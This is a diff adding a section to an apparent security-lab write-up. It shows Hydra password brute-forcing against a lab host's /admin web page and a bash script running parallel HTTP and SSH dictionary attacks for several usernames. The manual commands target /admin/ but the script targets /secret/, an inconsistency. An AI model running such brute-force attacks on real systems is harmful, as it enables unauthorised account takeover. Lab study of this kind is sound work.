@@ -259,8 +259,48 @@ dirb http://target.com -o scan_results.txt|
 
 ***
 
-## Cracking the http password
+## Cracking the http password 
 
 Going to the (http://10.0.5.21/admin) link we can see a password promoted page. Now let's crack it! 
 <img width="940" height="553" alt="image" src="https://github.com/user-attachments/assets/3076782a-799c-4e1b-8a99-1037d9cf20f6" />
+
+
+For this we can use Hydra <br>
+We have used Hydra in the last lab and this time it's very similar but we have a lot of files to intake and a lot of results to spit out and not enough time so using some scripting skills we can run all of the hydra commands we need at once. This make the process much easier and wayyy less time consuming. <br>
+
+
+typically if you were going to run everything maunualy you could run it like this
+```
+hydra -l frodo -P frodo_mangled.txt 10.0.5.21 http-get /admin/
+hydra -l samwise -P samwise_mangled.txt 10.0.5.21 http-get /admin/  
+hydra -l bilbo -P bilbo_mangled.txt 10.0.5.21 http-get /admin/
+hydra -l pippin -P pipin_mangled.txt 10.0.5.21 http-get /admin/
+```
+and with ``ssh`` just replace the ``/admin/`` part and add the last names to the user as per lab institutions. <br>
+
+
+**Or you can you this epic script:**
+```bash
+#!/bin/bash
+
+# HTTP attacks in background
+for user in frodo samwise bilbo pippin; do
+    hydra -l "$user" -P "${user}_mangled.txt" 10.0.5.21 http-get /secret/ -o "${user}_http_results.txt" &
+done
+
+# SSH attacks in background  
+for user in frodo samwise bilbo; do
+    hydra -l "$user.baggins" -P "${user}_mangled.txt" 10.0.5.21 ssh -o "${user}_ssh_results.txt" &
+done
+
+# Wait for all to complete
+wait
+
+# Show results
+echo "=== COMPLETE ==="
+grep "login" *_results.txt
+
+```
+
+
 
